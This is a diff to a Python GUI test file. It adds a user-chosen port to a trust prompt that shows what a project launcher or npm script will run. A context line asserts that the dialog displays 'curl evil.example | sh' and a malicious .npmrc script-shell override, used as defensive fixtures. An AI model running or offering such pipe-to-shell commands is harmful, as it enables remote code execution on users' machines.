@@ -6049,7 +6049,7 @@ def test_a_confirmation_lands_over_the_list_and_blocks_the_whole_app(
 
 
 def trust_text(
-    window, monkeypatch, project: Path, resolved: str, argv, npm_shown=()
+    window, monkeypatch, project: Path, resolved: str, argv, npm_shown=(), port=None
 ) -> str:
     """The text the trust prompt would show, without opening a real modal."""
     from PySide6.QtWidgets import QMessageBox
@@ -6061,7 +6061,7 @@ def trust_text(
         return QMessageBox.StandardButton.No
 
     monkeypatch.setattr(QMessageBox, "exec", capture)
-    window._confirm_dialog(project, resolved, argv, npm_shown)
+    window._confirm_dialog(project, resolved, argv, npm_shown, port)
     return seen["text"]
 
 
@@ -6082,6 +6082,23 @@ def test_the_trust_dialog_shows_what_npm_will_run(qtbot, built, monkeypatch) -> 
 
     assert "predev: curl evil.example | sh" in text
     assert ".npmrc: script-shell=./x.sh" in text
+
+
+def test_the_trust_dialog_says_the_port_the_user_chose(
+    qtbot, built, monkeypatch
+) -> None:
+    """LWSM-1628 § 4.1. The command shown is the one the yes is bound to, and it
+    runs on the user's port, so the dialog says so. With no such port it says
+    nothing about one."""
+    window, _ = window_for(qtbot, built, [record("a", 5005)], FakeProbe())
+    command = ("php", "-S", "localhost:8080")
+    shown = (Path("/srv/a"), "/srv/a/index.php", command)
+
+    plain = trust_text(window, monkeypatch, *shown)
+    chosen = trust_text(window, monkeypatch, *shown, port=8123)
+
+    assert "'localhost:8080'" in chosen
+    assert chosen == f"{plain}\n\nIt will use the port you chose, 8123."
 
 
 def test_an_npm_script_cannot_add_a_line_to_the_trust_prompt(
@@ -9811,7 +9828,10 @@ def test_a_browser_the_cut_short_scan_never_reached_is_not_called_uninstalled(
 class Refusal:
     """A `LauncherUntrusted`-shaped refusal, carrying what the dialog reads."""
 
-    def __init__(self, resolved=None, argv=(), fingerprint="fp", npm_shown=()) -> None:
+    def __init__(
+        self, resolved=None, argv=(), fingerprint="fp", npm_shown=(), port=None
+    ) -> None:
+        self.port = port
         self.resolved = resolved
         self.argv = argv
         self.fingerprint = fingerprint
@@ -9999,7 +10019,7 @@ def test_the_trust_dialog_shows_the_launcher_when_the_argv_is_empty(
     window, _ = trust_window(
         qtbot,
         built,
-        lambda p, resolved, argv, npm_shown: shown.append(resolved) or False,
+        lambda p, resolved, argv, npm_shown, port: shown.append(resolved) or False,
     )
 
     window._ask_to_trust(Path("/srv/a"), Refusal(resolved=Path("/srv/a/start.sh")))
@@ -10015,7 +10035,7 @@ def test_the_trust_prompt_is_handed_the_npm_material(qtbot, built) -> None:
     window, _ = trust_window(
         qtbot,
         built,
-        lambda p, resolved, argv, npm_shown: shown.append(npm_shown) or False,
+        lambda p, resolved, argv, npm_shown, port: shown.append(npm_shown) or False,
     )
     material = (("dev", "vite"),)
 
@@ -10024,6 +10044,22 @@ def test_the_trust_prompt_is_handed_the_npm_material(qtbot, built) -> None:
     )
 
     assert shown == [material]
+
+
+def test_the_trust_prompt_is_handed_the_users_port(qtbot, built) -> None:
+    """LWSM-1628 § 4.1, for Start, Restart and every retry: all raise it here."""
+    shown: list = []
+    window, _ = trust_window(
+        qtbot,
+        built,
+        lambda p, resolved, argv, npm_shown, port: shown.append(port) or False,
+    )
+
+    window._ask_to_trust(
+        Path("/srv/a"), Refusal(argv=("php", "-S", "localhost:8080"), port=8123)
+    )
+
+    assert shown == [8123]
 
 
 def test_a_trust_prompt_with_nothing_to_show_is_refused_rather_than_shown(
@@ -10039,7 +10075,7 @@ def test_a_trust_prompt_with_nothing_to_show_is_refused_rather_than_shown(
     window, controller = trust_window(
         qtbot,
         built,
-        lambda p, resolved, argv, npm_shown: shown.append(resolved) or True,
+        lambda p, resolved, argv, npm_shown, port: shown.append(resolved) or True,
     )
     controller.confirm_and_start = lambda path, fingerprint: granted.append(path)
 
@@ -12093,7 +12129,7 @@ def test_ticking_asks_about_an_unconfirmed_launcher_and_a_yes_trusts_it(
     qtbot, built, tmp_path, monkeypatch
 ) -> None:
     refusal = Refusal(
-        resolved="/srv/b/start.sh", argv=("./start.sh",), fingerprint="fp9"
+        resolved="/srv/b/start.sh", argv=("./start.sh",), fingerprint="fp9", port=8123
     )
     window, _controller, saves, asked, trusted = login_window(
         qtbot, built, tmp_path, monkeypatch, check=refusal
@@ -12101,7 +12137,7 @@ def test_ticking_asks_about_an_unconfirmed_launcher_and_a_yes_trusts_it(
 
     row_named(window, "b").login_action.trigger()
 
-    assert [args[1] for args in asked] == ["/srv/b/start.sh"]
+    assert [(args[1], args[4]) for args in asked] == [("/srv/b/start.sh", 8123)]
     assert trusted == [(Path("/srv/b"), "fp9")]
     assert ticked(saves) == [[False, True]]
 
